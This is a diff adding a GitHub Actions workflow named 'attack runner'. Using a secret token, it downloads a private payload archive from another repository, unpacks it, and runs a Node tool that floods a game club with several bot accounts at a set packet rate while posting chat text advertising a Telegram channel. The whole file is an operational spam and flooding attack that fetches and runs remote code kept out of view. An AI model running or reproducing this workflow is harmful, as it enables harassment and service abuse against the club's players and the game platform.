@@ -1,0 +1,93 @@
+name: attack runner
+
+on:
+  workflow_dispatch:
+    inputs:
+      club:
+        description: "club tag (#TAG)"
+        required: true
+        default: "#GQ00PPYJ0"
+      accounts:
+        description: "account indices (comma separated)"
+        required: false
+        default: "1,2,3"
+      bots:
+        description: "max bots"
+        required: false
+        default: "3"
+      seconds:
+        description: "attack duration, seconds"
+        required: false
+        default: "20"
+      rate:
+        description: "max packets per second"
+        required: false
+        default: "40"
+      text:
+        description: "chat text"
+        required: false
+        default: "t.me/privategear"
+
+permissions:
+  contents: read
+
+concurrency:
+  group: attack-runner
+  cancel-in-progress: false
+
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: Start marker
+        run: echo "T_JOB_START=$(date -u +%s) $(date -u +%Y-%m-%dT%H:%M:%SZ)"
+
+      - name: Setup Node 20
+        uses: actions/setup-node@v4
+        with:
+          node-version: "20"
+
+      - name: Fetch private payload
+        env:
+          NB_TOKEN: ${{ secrets.NB_TOKEN }}
+        run: |
+          set -euo pipefail
+          mkdir -p work
+          curl -fsSL --retry 3 -H "Authorization: Bearer $NB_TOKEN" \
+            -H "Accept: application/vnd.github.raw" \
+            "https://api.github.com/repos/Patrick-9936/nb-fresh/contents/payload/attack-runner.tar.gz" \
+            -o work/payload.tar.gz
+          tar -xzf work/payload.tar.gz -C work
+          rm -f work/payload.tar.gz
+          echo "T_PREP_DONE=$(date -u +%s) $(date -u +%Y-%m-%dT%H:%M:%SZ)"
+          ls work
+
+      - name: Attack
+        env:
+          CLUB: ${{ inputs.club }}
+          ACCOUNTS: ${{ inputs.accounts }}
+          BOTS: ${{ inputs.bots }}
+          DURATION_SEC: ${{ inputs.seconds }}
+          RATE: ${{ inputs.rate }}
+          TEXT: ${{ inputs.text }}
+        run: |
+          set -uo pipefail
+          MIN=$(awk "BEGIN{printf \"%.5f\", ${DURATION_SEC}/60}")
+          echo "T_NODE_START=$(date -u +%s) $(date -u +%Y-%m-%dT%H:%M:%SZ) club=$CLUB accounts=$ACCOUNTS bots=$BOTS seconds=$DURATION_SEC rate=$RATE"
+          cd work
+          node tools/club-rush.js attack \
+            --club "$CLUB" \
+            --accounts "$ACCOUNTS" \
+            --bots "$BOTS" \
+            --minutes "$MIN" \
+            --max-rate "$RATE" \
+            --burst-delay 250 \
+            --message-cycle 10 \
+            --text "$TEXT" \
+            --exit-mode end \
+            --direct \
+            --concurrency 8
+          rc=$?
+          echo "T_NODE_END=$(date -u +%s) $(date -u +%Y-%m-%dT%H:%M:%SZ) rc=$rc"
+          exit $rc
